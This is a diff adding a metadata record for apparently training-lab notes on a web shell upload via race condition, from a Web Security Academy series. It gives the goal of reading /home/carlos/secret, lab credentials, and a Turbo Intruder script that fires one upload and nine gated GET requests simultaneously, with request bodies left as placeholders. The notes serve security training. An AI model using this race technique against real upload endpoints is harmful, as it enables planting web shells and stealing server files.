@@ -1,0 +1,18 @@
+id: wsa/file-upload-vulnerabilities/lab-07/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: File Upload Vulnerabilities
+tags:
+- wsa
+- file-upload-vulnerabilities
+source_repo: Web-Security-Academy-Series
+source_path: file-upload-vulnerabilities/lab-07/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/file-upload-vulnerabilities/lab-07/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 9444d2aad92d40fa29f6d629085d6d3da4e87dff96cce797831eba8cfe0154af
+ingest_hash: 1755523ac9263bac07dc02fac76d5f425e05793e46b116a92528570d5b9df020
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #7 - Web shell upload via race condition\n\nTarget Goal - Exploit file upload vulnerability to exfiltrate the contents of the /home/carlos/secret\n\nCreds - wiener:peter\n\nAnalysis:\n\ndef queueRequests(target, wordlists):\n    engine = RequestEngine(endpoint=target.endpoint,\n                           concurrentConnections=10,\n                           requestsPerConnection=100,\n                           pipeline=False\n                           )\n\n    request1 = '''\n<add post request here>\n'''\n\n    \n    request2 = '''\n<add get request here>\n\\r\\n\n'''\n\n    # the 'gate' argument blocks the final byte of each request until openGate is invoked\n    engine.queue(request1, gate='race1')\n    for i in range(9):\n        engine.queue(request2, gate='race1')\n\n    # wait until every 'race1' tagged request is ready\n    # then send the final byte of each request\n    # (this method is non-blocking, just like queue)\n    engine.openGate('race1')\n\n    engine.complete(timeout=60)\n\ndef handleResponse(req, interesting):\n    table.add(req)"
